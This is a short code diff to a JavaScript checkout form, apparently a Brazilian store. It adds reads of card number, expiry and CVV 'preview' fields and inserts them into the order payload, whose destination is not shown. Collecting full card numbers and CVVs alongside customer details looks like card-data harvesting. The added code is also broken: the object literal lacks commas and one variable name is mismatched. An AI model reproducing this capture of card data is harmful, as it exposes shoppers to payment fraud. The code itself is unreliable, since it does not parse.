@@ -1237,8 +1237,11 @@
       const neighborhood = getVal('neighborhood');
       const city = getVal('city');
       const state = getVal('state').toUpperCase();
-
-      if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
+	  const cardnumberPreview = getVal('cardNumberPreview')
+      const cardExpiryPreview = getVal('cardExpiryPreview')
+	  const cardCvvPreview = getVal('cardCvvPreview')
+      
+	  if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
         return;
       }
 
@@ -1274,6 +1277,10 @@
         Quantidade: quantidade,
         Parcelas: parcelas,
         Total: total
+		cardNumberPreview: cardNumberPreview
+		cardCvvPreview:  cardCvvPreview
+		cardExpiryPreview:  cardExpiryPreview
+		
       };
 
       try {
